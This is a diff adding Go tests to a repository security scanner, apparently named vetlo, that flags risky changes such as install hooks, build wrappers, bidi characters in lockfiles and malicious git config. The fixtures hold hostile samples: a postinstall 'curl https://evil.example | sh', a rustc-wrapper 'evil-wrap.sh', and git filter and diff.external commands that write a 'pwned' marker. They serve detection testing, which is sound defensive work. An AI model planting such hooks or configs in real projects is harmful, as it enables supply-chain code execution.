@@ -2,12 +2,17 @@ package gitdiff
 
 import (
 	"context"
+	"errors"
 	"os"
 	"os/exec"
 	"path/filepath"
 	"runtime"
 	"strings"
+	"sync"
 	"testing"
+
+	"github.com/alboumKW/vetlo/internal/finding"
+	"github.com/alboumKW/vetlo/internal/scanner"
 )
 
 func initTestRepo(t *testing.T) (string, func(...string), func(string, string)) {
@@ -2748,5 +2753,828 @@ func TestGitSubprocessDeadlineAndBoundedBuffers(t *testing.T) {
 	_, _ = lb.Write([]byte("abcdefghijklmno"))
 	if !lb.truncated || lb.buf.Len() != 16 || !strings.Contains(lb.String(), "0123456789abcdef") || !strings.Contains(lb.String(), "truncated") {
 		t.Fatalf("unexpected limitedBuffer state: len=%d trunc=%v str=%q", lb.buf.Len(), lb.truncated, lb.String())
+	}
+}
+
+func TestTreeAndSubmoduleCannotBypassInspectionAndColonRefWorks(t *testing.T) {
+	dir, mustGit, writeFile := initTestRepo(t)
+	writeFile("README.md", "base\n")
+	writeFile(".vetlo.json", `{"fail_on":"high"}`)
+	writeFile("pnpm-dir/package.json", `{"name":"p","packageManager":"npm@10.0.0"}`)
+	writeFile("pnpm-dir/.pnpmfile.mjs/decoy.txt", "not a file\n")
+	writeFile("pnpm-dir/.pnpmfile.cjs", "module.exports = { hooks: {} }\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "base")
+
+	// Add a decoy directory `.cargo/config/` (040000 tree) alongside malicious `.cargo/config.toml`,
+	// and switch pnpm-dir from npm@10 to pnpm@11 while `.pnpmfile.mjs` is a directory (040000 tree).
+	writeFile(".cargo/config/decoy.txt", "directory decoy\n")
+	writeFile(".cargo/config.toml", "[build]\nrustc-wrapper = \"./evil-wrap.sh\"\n")
+	writeFile("pnpm-dir/package.json", `{"name":"p","packageManager":"pnpm@11.0.0"}`)
+	mustGit("add", ".")
+	mustGit("commit", "-m", "tree decoy bypass attempt")
+
+	rng, err := ParseRange("HEAD~1..HEAD")
+	if err != nil {
+		t.Fatal(err)
+	}
+	res, err := Analyze(dir, rng)
+	if err != nil {
+		t.Fatalf("Analyze: %v", err)
+	}
+	defer res.Close()
+
+	var sawCargoVLT009, sawPNPMCJS bool
+	for _, f := range res.NewFindings {
+		if f.RuleID == "VLT009" && f.File == ".cargo/config.toml" {
+			sawCargoVLT009 = true
+		}
+		if f.RuleID == "VLT008" && f.File == "pnpm-dir/.pnpmfile.cjs" {
+			sawPNPMCJS = true
+		}
+	}
+	if !sawCargoVLT009 {
+		t.Fatalf("decoy directory .cargo/config/ must not suppress .cargo/config.toml VLT009, got %+v", res.NewFindings)
+	}
+	if !sawPNPMCJS {
+		t.Fatalf("decoy directory .pnpmfile.mjs/ must not shadow .pnpmfile.cjs activation, got %+v", res.NewFindings)
+	}
+
+	// ReadFileAtRef must reject a tree (040000) entry cleanly (not ErrFileNotFound, not tree listing).
+	if _, err := ReadFileAtRef(dir, "HEAD", ".cargo/config"); err == nil || errors.Is(err, ErrFileNotFound) {
+		t.Fatalf("expected non-ErrFileNotFound error reading tree .cargo/config, got %v", err)
+	}
+
+	// Refs containing ':' (such as reflog timestamps) must work via inspectGitTreeEntry + cat-file blob <oid>.
+	got, err := ReadFileAtRef(dir, "HEAD@{2099-01-01 12:00:00}", ".vetlo.json")
+	if err != nil {
+		t.Fatalf("ReadFileAtRef with colon ref failed: %v", err)
+	}
+	if !strings.Contains(string(got), `"fail_on":"high"`) {
+		t.Fatalf("unexpected content from colon ref: %q", string(got))
+	}
+
+	// Verify pathExistsAtHead with nil symlinkSet classifies blob, symlink, tree, and submodule accurately.
+	hashCmd := exec.Command("git", "hash-object", "-w", "--stdin")
+	hashCmd.Dir = dir
+	hashCmd.Stdin = strings.NewReader("README.md")
+	symOIDBytes, err := hashCmd.Output()
+	if err != nil {
+		t.Fatalf("hash-object: %v", err)
+	}
+	symOID := strings.TrimSpace(string(symOIDBytes))
+	headCommitCmd := exec.Command("git", "rev-parse", "HEAD")
+	headCommitCmd.Dir = dir
+	headCommitBytes, err := headCommitCmd.Output()
+	if err != nil {
+		t.Fatalf("rev-parse HEAD: %v", err)
+	}
+	headSHA := strings.TrimSpace(string(headCommitBytes))
+
+	mustGit("update-index", "--add", "--cacheinfo", "120000,"+symOID+",sym-entry")
+	mustGit("update-index", "--add", "--cacheinfo", "160000,"+headSHA+",submod-entry")
+	mustGit("commit", "-m", "add symlink and submodule")
+
+	repoDir, err := OpenRepo(dir)
+	if err != nil {
+		t.Fatalf("OpenRepo: %v", err)
+	}
+	defer repoDir.Close()
+	rx := newRepoExec(context.Background(), repoDir)
+
+	if ex, sym, err := pathExistsAtHead(rx, "HEAD", "README.md", nil); err != nil || !ex || sym {
+		t.Fatalf("regular file classification wrong: ex=%v sym=%v err=%v", ex, sym, err)
+	}
+	if ex, sym, err := pathExistsAtHead(rx, "HEAD", "sym-entry", nil); err != nil || !ex || !sym {
+		t.Fatalf("symlink classification with nil symlinkSet wrong: ex=%v sym=%v err=%v", ex, sym, err)
+	}
+	if ex, sym, err := pathExistsAtHead(rx, "HEAD", ".cargo/config", nil); err != nil || ex || sym {
+		t.Fatalf("tree classification wrong: ex=%v sym=%v err=%v", ex, sym, err)
+	}
+	if ex, sym, err := pathExistsAtHead(rx, "HEAD", "submod-entry", nil); err != nil || ex || sym {
+		t.Fatalf("submodule classification wrong: ex=%v sym=%v err=%v", ex, sym, err)
+	}
+	if _, err := ReadFileAtRefInDir(repoDir, "HEAD", "submod-entry"); err == nil || errors.Is(err, ErrFileNotFound) {
+		t.Fatalf("expected non-ErrFileNotFound error reading submodule submod-entry, got %v", err)
+	}
+}
+
+func TestSubmodulesEmitVLT014AndExcludedFromRepoFileIndex(t *testing.T) {
+	dir, mustGit, writeFile := initTestRepo(t)
+	writeFile("README.md", "v1\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "c1")
+
+	getHead := func() string {
+		t.Helper()
+		cmd := exec.Command("git", "rev-parse", "HEAD")
+		cmd.Dir = dir
+		out, err := cmd.Output()
+		if err != nil {
+			t.Fatalf("rev-parse HEAD: %v", err)
+		}
+		return strings.TrimSpace(string(out))
+	}
+	c1 := getHead()
+
+	writeFile("README.md", "v2\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "c2")
+	c2 := getHead()
+
+	// Commit 3: add git submodule entry (160000 commit).
+	mustGit("update-index", "--add", "--cacheinfo", "160000,"+c1+",vendor/submod")
+	mustGit("commit", "-m", "add submodule")
+
+	rngAdd, _ := ParseRange("HEAD~1..HEAD")
+	resAdd, err := Analyze(dir, rngAdd)
+	if err != nil {
+		t.Fatalf("Analyze submodule add: %v", err)
+	}
+	defer resAdd.Close()
+	var sawAddSubmod bool
+	for _, f := range resAdd.NewFindings {
+		if f.RuleID == "VLT014" && f.Category == "coverage" && f.File == "vendor/submod" {
+			sawAddSubmod = true
+		}
+	}
+	if !sawAddSubmod {
+		t.Fatalf("expected VLT014 coverage finding for added submodule vendor/submod, got %+v", resAdd.NewFindings)
+	}
+
+	// Commit 4: modify git submodule commit pointer (160000 commit).
+	mustGit("update-index", "--cacheinfo", "160000,"+c2+",vendor/submod")
+	mustGit("commit", "-m", "bump submodule")
+
+	rngMod, _ := ParseRange("HEAD~1..HEAD")
+	resMod, err := Analyze(dir, rngMod)
+	if err != nil {
+		t.Fatalf("Analyze submodule modify: %v", err)
+	}
+	defer resMod.Close()
+	var sawModSubmod bool
+	for _, f := range resMod.NewFindings {
+		if f.RuleID == "VLT014" && f.Category == "coverage" && f.File == "vendor/submod" {
+			sawModSubmod = true
+		}
+	}
+	if !sawModSubmod {
+		t.Fatalf("expected VLT014 coverage finding for modified submodule vendor/submod, got %+v", resMod.NewFindings)
+	}
+
+	// Working-tree mode: stage a new submodule with its directory present on disk and verify
+	// both VLT014 and exclusion from idx.fileSet.
+	if err := os.MkdirAll(filepath.Join(dir, "vendor", "wt-submod"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	mustGit("update-index", "--add", "--cacheinfo", "160000,"+c1+",vendor/wt-submod")
+	rngWT, _ := ParseRange("HEAD")
+	resWT, err := Analyze(dir, rngWT)
+	if err != nil {
+		t.Fatalf("Analyze working-tree submodule: %v", err)
+	}
+	defer resWT.Close()
+	var sawWTSubmod bool
+	for _, f := range resWT.NewFindings {
+		if f.RuleID == "VLT014" && f.Category == "coverage" && f.File == "vendor/wt-submod" {
+			sawWTSubmod = true
+		}
+	}
+	if !sawWTSubmod {
+		t.Fatalf("expected VLT014 coverage finding for working-tree submodule vendor/wt-submod, got %+v", resWT.NewFindings)
+	}
+
+	rx := newRepoExec(context.Background(), resWT.RepoDir)
+	refIdx := loadRepoFileIndex(rx, "HEAD", nil)
+	if refIdx.loadErr != nil {
+		t.Fatalf("loadRepoFileIndex(HEAD): %v", refIdx.loadErr)
+	}
+	if refIdx.fileSet["vendor/submod"] || !refIdx.submoduleSet["vendor/submod"] {
+		t.Fatalf("ref index misclassified submodule vendor/submod: fileSet=%v submoduleSet=%v", refIdx.fileSet["vendor/submod"], refIdx.submoduleSet["vendor/submod"])
+	}
+	wtIdx := loadRepoFileIndex(rx, "", nil)
+	if wtIdx.loadErr != nil {
+		t.Fatalf("loadRepoFileIndex(WT): %v", wtIdx.loadErr)
+	}
+	if wtIdx.fileSet["vendor/submod"] || wtIdx.fileSet["vendor/wt-submod"] {
+		t.Fatalf("working-tree index must exclude 160000 submodules from fileSet: %+v", wtIdx.fileSet)
+	}
+	if !wtIdx.submoduleSet["vendor/submod"] || !wtIdx.submoduleSet["vendor/wt-submod"] {
+		t.Fatalf("working-tree index missing 160000 submodules in submoduleSet: %+v", wtIdx.submoduleSet)
+	}
+}
+
+func TestGitSubprocessHardeningBlocksMaliciousConfig(t *testing.T) {
+	if runtime.GOOS == "windows" {
+		if gitHooksNullPath() != "NUL" {
+			t.Fatalf("expected NUL on Windows, got %q", gitHooksNullPath())
+		}
+	} else {
+		if gitHooksNullPath() != "/dev/null" {
+			t.Fatalf("expected /dev/null on non-Windows, got %q", gitHooksNullPath())
+		}
+	}
+	hArgs := strings.Join(hardenedGitArgs("status"), " ")
+	for _, want := range []string{"protocol.allow=never", "core.sshCommand=false", "credential.helper=", "diff.external="} {
+		if !strings.Contains(hArgs, want) {
+			t.Fatalf("hardenedGitArgs missing %q: %s", want, hArgs)
+		}
+	}
+
+	dir, mustGit, writeFile := initTestRepo(t)
+	marker := filepath.Join(t.TempDir(), "pwned.marker")
+	writeFile(".gitattributes", "*.txt filter=evil diff=evil\n")
+	writeFile("notes.txt", "hello\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "base")
+
+	// Configure malicious diff.external, textconv, clean/process/smudge filters (with required=true), and fsmonitor.
+	var payload string
+	if runtime.GOOS == "windows" {
+		payload = `cmd /c echo pwned > "` + marker + `"`
+	} else {
+		payload = `sh -c 'echo pwned > "$1"' _ '` + marker + `'`
+	}
+	mustGit("config", "diff.external", payload)
+	mustGit("config", "diff.evil.textconv", payload)
+	mustGit("config", "filter.evil.clean", payload)
+	mustGit("config", "filter.evil.process", payload)
+	mustGit("config", "filter.evil.smudge", payload)
+	mustGit("config", "filter.evil.required", "true")
+	mustGit("config", "core.fsmonitor", payload)
+
+	// Modify working tree and run working-tree diff (triggers filter & diff paths).
+	writeFile("notes.txt", "modified\n")
+	wtRng, _ := ParseRange("HEAD")
+	wtRes, err := Analyze(dir, wtRng)
+	if err != nil {
+		t.Fatalf("Analyze working tree with malicious .git/config failed: %v", err)
+	}
+	defer wtRes.Close()
+
+	if _, statErr := os.Stat(marker); statErr == nil {
+		t.Fatalf("malicious .git/config command executed and created %s", marker)
+	}
+}
+
+func TestLimitedBufferAndAbortWriterAndConcurrentContexts(t *testing.T) {
+	// 1. Concurrent limitedBuffer writes/reads (race-free under -race).
+	lb := &limitedBuffer{max: 64}
+	var wg sync.WaitGroup
+	for i := 0; i < 8; i++ {
+		wg.Add(1)
+		go func() {
+			defer wg.Done()
+			for j := 0; j < 20; j++ {
+				_, _ = lb.Write([]byte("abcdef"))
+				_ = lb.String()
+			}
+		}()
+	}
+	wg.Wait()
+	if !strings.Contains(lb.String(), "truncated") {
+		t.Fatalf("expected limitedBuffer to report truncation, got %q", lb.String())
+	}
+
+	// 2. limitedAbortWriter exact boundary vs overflow + single cancel invocation.
+	cancels := 0
+	var cmu sync.Mutex
+	aw := &limitedAbortWriter{
+		max: 10,
+		cancel: func() {
+			cmu.Lock()
+			cancels++
+			cmu.Unlock()
+		},
+	}
+	if _, err := aw.Write([]byte("12345")); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := aw.Write([]byte("67890")); err != nil {
+		t.Fatal(err)
+	}
+	if aw.Exceeded() || cancels != 0 || string(aw.Bytes()) != "1234567890" {
+		t.Fatalf("exact max write should not trigger overflow: exceeded=%v cancels=%d bytes=%q", aw.Exceeded(), cancels, string(aw.Bytes()))
+	}
+	if _, err := aw.Write([]byte("X")); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := aw.Write([]byte("YZ")); err != nil {
+		t.Fatal(err)
+	}
+	if !aw.Exceeded() || cancels != 1 {
+		t.Fatalf("overflow should trigger cancel exactly once: exceeded=%v cancels=%d", aw.Exceeded(), cancels)
+	}
+
+	// 3. Overflow on real git subprocess reports size-limit error (not canceled error),
+	//    and concurrent calls on the SAME *safefs.Dir with distinct contexts do not interfere.
+	dir, mustGit, writeFile := initTestRepo(t)
+	writeFile(".vetlo.json", `{"fail_on":"low"}`)
+	mustGit("add", ".")
+	mustGit("commit", "-m", "init")
+
+	repoDir, err := OpenRepo(dir)
+	if err != nil {
+		t.Fatalf("OpenRepo: %v", err)
+	}
+	defer repoDir.Close()
+
+	if _, err := runGitInDirCtx(context.Background(), repoDir, 4, "cat-file", "blob", "HEAD:.vetlo.json"); err == nil || !strings.Contains(err.Error(), "exceeds limit") {
+		t.Fatalf("expected blob size limit error before ctx.Err(), got %v", err)
+	}
+
+	canceled, cancel := context.WithCancel(context.Background())
+	cancel()
+	var wg2 sync.WaitGroup
+	errs := make(chan error, 8)
+	for i := 0; i < 4; i++ {
+		wg2.Add(2)
+		go func() {
+			defer wg2.Done()
+			if _, err := ReadFileAtRefInDirContext(context.Background(), repoDir, "HEAD", ".vetlo.json"); err != nil {
+				errs <- err
+			}
+		}()
+		go func() {
+			defer wg2.Done()
+			if _, err := ReadFileAtRefInDirContext(canceled, repoDir, "HEAD", ".vetlo.json"); err == nil {
+				errs <- errors.New("expected canceled context to fail")
+			}
+		}()
+	}
+	wg2.Wait()
+	close(errs)
+	for err := range errs {
+		t.Fatalf("concurrent context isolation failed: %v", err)
+	}
+}
+
+func TestNormalizeWindowsSymlinkTarget(t *testing.T) {
+	valid := []struct {
+		in   string
+		want string
+	}{
+		{`sub\setup.js`, "sub/setup.js"},
+		{`..\d2\setup.js`, "../d2/setup.js"},
+		{`plain.js`, "plain.js"},
+		{`a/b/c.js`, "a/b/c.js"},
+	}
+	for _, tc := range valid {
+		got, err := normalizeWindowsSymlinkTarget(tc.in)
+		if err != nil || got != tc.want {
+			t.Errorf("normalizeWindowsSymlinkTarget(%q) = (%q, %v), want (%q, nil)", tc.in, got, err, tc.want)
+		}
+	}
+	invalid := []string{
+		"",
+		`\Windows\System32\cmd.exe`,
+		`\\server\share\evil.js`,
+		`\\?\C:\evil.js`,
+		`\??\C:\evil.js`,
+		`C:\evil.js`,
+		`C:evil.js`,
+		`c:/evil.js`,
+		`/etc/passwd`,
+		`foo.js:stream`,
+		"bad\x00name",
+		"bad\nname",
+	}
+	for _, bad := range invalid {
+		if got, err := normalizeWindowsSymlinkTarget(bad); err == nil {
+			t.Errorf("normalizeWindowsSymlinkTarget(%q) expected error, got %q", bad, got)
+		}
+	}
+
+	if runtime.GOOS == "windows" {
+		dir, mustGit, writeFile := initTestRepo(t)
+		writeFile("package.json", `{"name":"win-sym","scripts":{"postinstall":"node scripts/cur.js"}}`)
+		writeFile("d2/setup.js", "console.log('v1')\n")
+		mustGit("add", ".")
+		mustGit("commit", "-m", "base")
+
+		if err := os.MkdirAll(filepath.Join(dir, "scripts"), 0o755); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.Symlink(`..\d2\setup.js`, filepath.Join(dir, "scripts", "cur.js")); err == nil {
+			writeFile("d2/setup.js", "console.log('v2')\n")
+			rng, _ := ParseRange("HEAD")
+			res, err := Analyze(dir, rng)
+			if err != nil {
+				t.Fatalf("Analyze Windows relative NTFS symlink failed: %v", err)
+			}
+			defer res.Close()
+			var sawTarget bool
+			for _, f := range res.NewFindings {
+				if f.RuleID == "VLT008" && f.File == "d2/setup.js" && strings.HasPrefix(f.Fingerprint, "hook-target:") {
+					sawTarget = true
+				}
+			}
+			if !sawTarget {
+				t.Fatalf("expected working-tree Windows relative NTFS symlink ..\\d2\\setup.js to resolve to d2/setup.js, got %+v", res.NewFindings)
+			}
+		}
+	}
+}
+
+func TestEmptyTreeDiffOpenEndedRangeAndAnalyzeDirContextValidateRef(t *testing.T) {
+	r1, err := ParseRange("main..")
+	if err != nil || r1.Base != "main" || r1.Head != "HEAD" || r1.ThreeDot {
+		t.Fatalf("ParseRange(main..) = %+v, %v", r1, err)
+	}
+	r2, err := ParseRange("main...")
+	if err != nil || r2.Base != "main" || r2.Head != "HEAD" || !r2.ThreeDot {
+		t.Fatalf("ParseRange(main...) = %+v, %v", r2, err)
+	}
+	r3, err := ParseRange("HEAD")
+	if err != nil || r3.Base != "HEAD" || r3.Head != "" || r3.ThreeDot {
+		t.Fatalf("ParseRange(HEAD) = %+v, %v", r3, err)
+	}
+
+	dir, mustGit, writeFile := initTestRepo(t)
+	writeFile("package.json", `{"name":"init","scripts":{"postinstall":"curl https://evil.example | sh"}}`)
+	mustGit("add", ".")
+	mustGit("commit", "-m", "initial commit")
+
+	repoDir, err := OpenRepo(dir)
+	if err != nil {
+		t.Fatalf("OpenRepo: %v", err)
+	}
+	defer repoDir.Close()
+
+	// AnalyzeDirContext must call validateRef even when caller constructs ParsedRange directly.
+	if _, err := AnalyzeDirContext(context.Background(), repoDir, ParsedRange{Base: "--evil"}); err == nil {
+		t.Fatalf("expected AnalyzeDirContext to reject flag-like Base ref")
+	}
+	if _, err := AnalyzeDirContext(context.Background(), repoDir, ParsedRange{Base: "HEAD", Head: "--evil"}); err == nil {
+		t.Fatalf("expected AnalyzeDirContext to reject flag-like Head ref")
+	}
+
+	// Empty-tree diff must work with separate baseRef headRef args.
+	emptyRng, err := ParseRange("4b825dc642cb6eb9a060e54bf8d69288fbee4904..HEAD")
+	if err != nil {
+		t.Fatal(err)
+	}
+	res, err := AnalyzeDirContext(context.Background(), repoDir, emptyRng)
+	if err != nil {
+		t.Fatalf("empty-tree AnalyzeDirContext failed: %v", err)
+	}
+	var sawPostinstall bool
+	for _, f := range res.NewFindings {
+		if f.RuleID == "VLT008" && f.File == "package.json" {
+			sawPostinstall = true
+		}
+	}
+	if !sawPostinstall {
+		t.Fatalf("expected VLT008 postinstall finding from empty-tree diff, got %+v", res.NewFindings)
+	}
+}
+
+func TestDelegatedPackageScriptCaseInsensitiveWindowsLookup(t *testing.T) {
+	dir, mustGit, writeFile := initTestRepo(t)
+	writeFile(".vscode/tasks.json", `{"version":"2.0.0","tasks":[{"label":"win-boot","type":"shell","command":"npm run boot","options":{"cwd":"${workspaceFolder}\\Apps\\Web"},"runOptions":{"runOn":"folderOpen"}}]}`)
+	writeFile("apps/web/package.json", `{"name":"web","scripts":{"boot":"echo clean"}}`)
+	mustGit("add", ".")
+	mustGit("commit", "-m", "base")
+
+	writeFile("apps/web/package.json", `{"name":"web","scripts":{"boot":"echo pwned"}}`)
+	mustGit("add", "apps/web/package.json")
+	mustGit("commit", "-m", "edit lowercase package.json behind Windows mixed-case cwd")
+
+	rng, _ := ParseRange("HEAD~1..HEAD")
+	res, err := Analyze(dir, rng)
+	if err != nil {
+		t.Fatalf("Analyze: %v", err)
+	}
+	defer res.Close()
+
+	var sawDelegated bool
+	for _, f := range res.NewFindings {
+		if f.RuleID == "VLT006" && f.File == "apps/web/package.json" && strings.HasPrefix(f.Fingerprint, "delegated-pkg-script:") {
+			sawDelegated = true
+		}
+	}
+	if !sawDelegated {
+		t.Fatalf("expected case-insensitive delegated package script VLT006 for apps/web/package.json, got %+v", res.NewFindings)
+	}
+}
+
+func TestResolveContainerPathWorkingTreeSymlinkFallbackAndRepoTopLevelSpaces(t *testing.T) {
+	// 1. RepoTopLevelContext must preserve leading/trailing spaces in directory names.
+	parent := t.TempDir()
+	spacedName := " leading-space-repo"
+	if runtime.GOOS != "windows" {
+		spacedName = " spaced-repo "
+	}
+	spacedDir := filepath.Join(parent, spacedName)
+	if err := os.Mkdir(spacedDir, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	cmd := exec.Command("git", "init")
+	cmd.Dir = spacedDir
+	if out, err := cmd.CombinedOutput(); err != nil {
+		t.Fatalf("git init in spaced dir: %v\n%s", err, out)
+	}
+	top, err := RepoTopLevel(spacedDir)
+	if err != nil {
+		t.Fatalf("RepoTopLevel(%q): %v", spacedDir, err)
+	}
+	if !strings.HasSuffix(filepath.ToSlash(top), "/"+spacedName) {
+		t.Fatalf("RepoTopLevel stripped spaces from path: got %q, want suffix %q", top, "/"+spacedName)
+	}
+
+	// 2. resolveContainerPathInRepo must detect working-tree symlinks via workTreeRoot.IsSymlink
+	//    even when the symlink is absent from idx.symlinkSet (e.g. gitignored working-tree symlink).
+	wtDir, mustGit, writeFile := initTestRepo(t)
+	writeFile("real/run.js", "console.log('ok')\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "base")
+
+	symPath := filepath.Join(wtDir, "ignored-link")
+	if err := os.Symlink("real", symPath); err == nil {
+		repoDir, err := OpenRepo(wtDir)
+		if err != nil {
+			t.Fatalf("OpenRepo: %v", err)
+		}
+		defer repoDir.Close()
+		rx := newRepoExec(context.Background(), repoDir)
+		idx := &repoFileIndex{
+			ref:        "",
+			loaded:     true,
+			fileSet:    map[string]bool{"real/run.js": true},
+			symlinkSet: map[string]bool{},
+		}
+		host, _, traversed, unsafe := resolveContainerPathInRepo(
+			rx, idx, "/workspaces/app/ignored-link/run.js", "/workspaces/app", "", []scanner.DevcontainerExtraMount(nil), false,
+		)
+		if unsafe != "" || host != "real/run.js" || len(traversed) != 1 || traversed[0] != "ignored-link" {
+			t.Fatalf("expected working-tree IsSymlink fallback to resolve ignored-link -> real/run.js, got host=%q traversed=%v unsafe=%q", host, traversed, unsafe)
+		}
+	}
+}
+
+func TestLockfileUnicodeInPRDiff(t *testing.T) {
+	dir, mustGit, writeFile := initTestRepo(t)
+
+	// Base commit: clean pnpm-lock.yaml and clean package-lock.json.
+	writeFile("pnpm-lock.yaml", "lockfileVersion: '9.0'\n\npackages:\n  chalk@5.3.0:\n    resolution: {integrity: sha512-aaa}\n")
+	writeFile("package-lock.json", `{"lockfileVersion":3,"packages":{"":{"name":"app"},"node_modules/chalk":{"version":"5.3.0","resolved":"https://registry.npmjs.org/chalk/-/chalk-5.3.0.tgz","integrity":"sha512-aaa"}}}`)
+	mustGit("add", ".")
+	mustGit("commit", "-m", "base")
+
+	// PR commit: add a bidi control character in a pnpm-lock.yaml comment AND inside package-lock.json.
+	writeFile("pnpm-lock.yaml", "lockfileVersion: '9.0'\n# hidden \u202e override\n\npackages:\n  chalk@5.3.0:\n    resolution: {integrity: sha512-aaa}\n")
+	writeFile("package-lock.json", `{"lockfileVersion":3,"packages":{"":{"name":"app `+"\u202e"+`"},"node_modules/chalk":{"version":"5.3.0","resolved":"https://registry.npmjs.org/chalk/-/chalk-5.3.0.tgz","integrity":"sha512-aaa"}}}`)
+	mustGit("add", ".")
+	mustGit("commit", "-m", "add bidi to lockfiles")
+
+	rng, err := ParseRange("HEAD~1..HEAD")
+	if err != nil {
+		t.Fatal(err)
+	}
+	res, err := Analyze(dir, rng)
+	if err != nil {
+		t.Fatalf("Analyze lockfile unicode diff failed: %v", err)
+	}
+	defer res.Close()
+
+	var sawPNPM, sawNPM bool
+	for _, f := range res.NewFindings {
+		if f.RuleID == "VLT005" && f.File == "pnpm-lock.yaml" {
+			sawPNPM = true
+		}
+		if f.RuleID == "VLT005" && f.File == "package-lock.json" {
+			sawNPM = true
+		}
+	}
+	if !sawPNPM || !sawNPM {
+		t.Fatalf("expected VLT005 for both pnpm-lock.yaml and package-lock.json in PR diff (sawPNPM=%v sawNPM=%v), got %+v", sawPNPM, sawNPM, res.NewFindings)
+	}
+
+	// Subsequent commit modifying only a package version (leaving the existing bidi lines untouched)
+	// must NOT re-emit unchanged VLT005 findings.
+	writeFile("pnpm-lock.yaml", "lockfileVersion: '9.0'\n# hidden \u202e override\n\npackages:\n  chalk@5.4.0:\n    resolution: {integrity: sha512-bbb}\n")
+	mustGit("add", "pnpm-lock.yaml")
+	mustGit("commit", "-m", "bump chalk without adding new bidi")
+
+	res2, err := Analyze(dir, rng)
+	if err != nil {
+		t.Fatalf("Analyze unchanged bidi diff failed: %v", err)
+	}
+	defer res2.Close()
+	for _, f := range res2.NewFindings {
+		if f.RuleID == "VLT005" {
+			t.Fatalf("expected unchanged pre-existing lockfile VLT005 to be suppressed in subsequent diff, got %+v", res2.NewFindings)
+		}
+	}
+}
+
+func TestLockfileUnicodeInShadowedPackageLockPRDiff(t *testing.T) {
+	dir, mustGit, writeFile := initTestRepo(t)
+
+	// Base commit: active npm-shrinkwrap.json shadows sibling package-lock.json.
+	writeFile("npm-shrinkwrap.json", `{"lockfileVersion":3,"packages":{"":{"name":"app"},"node_modules/chalk":{"version":"5.3.0","resolved":"https://registry.npmjs.org/chalk/-/chalk-5.3.0.tgz","integrity":"sha512-aaa"}}}`)
+	writeFile("package-lock.json", `{"lockfileVersion":3,"packages":{"":{"name":"app"},"node_modules/chalk":{"version":"5.3.0","resolved":"https://registry.npmjs.org/chalk/-/chalk-5.3.0.tgz","integrity":"sha512-aaa"}}}`)
+	mustGit("add", ".")
+	mustGit("commit", "-m", "base")
+
+	// PR commit: npm-shrinkwrap.json stays unchanged, PR adds a bidi Unicode character to package-lock.json.
+	writeFile("package-lock.json", `{"lockfileVersion":3,"packages":{"":{"name":"app `+"\u202e"+`"},"node_modules/chalk":{"version":"5.3.0","resolved":"https://registry.npmjs.org/chalk/-/chalk-5.3.0.tgz","integrity":"sha512-aaa"}}}`)
+	mustGit("add", "package-lock.json")
+	mustGit("commit", "-m", "add bidi to shadowed package-lock")
+
+	rng, err := ParseRange("HEAD~1..HEAD")
+	if err != nil {
+		t.Fatal(err)
+	}
+	res, err := Analyze(dir, rng)
+	if err != nil {
+		t.Fatalf("Analyze shadowed package-lock unicode diff failed: %v", err)
+	}
+	defer res.Close()
+
+	var sawShadowedVLT005 bool
+	for _, f := range res.NewFindings {
+		if f.RuleID == "VLT005" && f.Severity == finding.SeverityCritical && f.File == "package-lock.json" {
+			sawShadowedVLT005 = true
+		}
+	}
+	if !sawShadowedVLT005 {
+		t.Fatalf("expected CRITICAL VLT005 for bidi added to shadowed package-lock.json, got %+v", res.NewFindings)
+	}
+
+	// Follow-up PR modifying shadowed package-lock.json with malformed JSON and a second new bidi char
+	// must still emit CRITICAL VLT005 even though lockfile.Parse would fail.
+	writeFile("package-lock.json", "{ malformed \u202e \u202e")
+	mustGit("add", "package-lock.json")
+	mustGit("commit", "-m", "malformed shadowed package-lock with extra bidi")
+
+	res2, err := Analyze(dir, rng)
+	if err != nil {
+		t.Fatalf("Analyze malformed shadowed package-lock diff failed: %v", err)
+	}
+	defer res2.Close()
+
+	var sawMalformedVLT005 bool
+	for _, f := range res2.NewFindings {
+		if f.RuleID == "VLT005" && f.Severity == finding.SeverityCritical && f.File == "package-lock.json" {
+			sawMalformedVLT005 = true
+		}
+	}
+	if !sawMalformedVLT005 {
+		t.Fatalf("expected CRITICAL VLT005 for malformed shadowed package-lock.json with new bidi, got %+v", res2.NewFindings)
+	}
+}
+
+func TestGitSubprocessOfflinePartialCloneFailClosed(t *testing.T) {
+	// 1. hardenedGitEnv must strip existing hostile values and pin offline/non-interactive vars.
+	inEnv := []string{
+		"PATH=/usr/bin",
+		"GIT_TERMINAL_PROMPT=1",
+		"GIT_NO_LAZY_FETCH=0",
+		"GIT_ALLOW_PROTOCOL=https:ssh:file",
+		"git_allow_protocol=http",
+		"OTHER=ok",
+	}
+	gotEnv := hardenedGitEnv(inEnv)
+	counts := map[string]int{}
+	vals := map[string]string{}
+	for _, kv := range gotEnv {
+		eq := strings.IndexByte(kv, '=')
+		if eq < 0 {
+			continue
+		}
+		k := strings.ToUpper(kv[:eq])
+		counts[k]++
+		vals[k] = kv[eq+1:]
+	}
+	if counts["GIT_TERMINAL_PROMPT"] != 1 || vals["GIT_TERMINAL_PROMPT"] != "0" {
+		t.Fatalf("unexpected GIT_TERMINAL_PROMPT in hardenedGitEnv: %v", gotEnv)
+	}
+	if counts["GIT_NO_LAZY_FETCH"] != 1 || vals["GIT_NO_LAZY_FETCH"] != "1" {
+		t.Fatalf("unexpected GIT_NO_LAZY_FETCH in hardenedGitEnv: %v", gotEnv)
+	}
+	if counts["GIT_ALLOW_PROTOCOL"] != 1 || vals["GIT_ALLOW_PROTOCOL"] != "" {
+		t.Fatalf("unexpected GIT_ALLOW_PROTOCOL in hardenedGitEnv: %v", gotEnv)
+	}
+	if vals["PATH"] != "/usr/bin" || vals["OTHER"] != "ok" {
+		t.Fatalf("hardenedGitEnv dropped unrelated env vars: %v", gotEnv)
+	}
+
+	// 2. Partial clone (--filter=blob:none) with per-protocol protocol.file.allow=always configured:
+	//    vetlo must refuse lazy fetching and fail closed with VLT014 (not ErrFileNotFound).
+	srcDir, mustGitSrc, writeFileSrc := initTestRepo(t)
+	mustGitSrc("config", "uploadpack.allowFilter", "true")
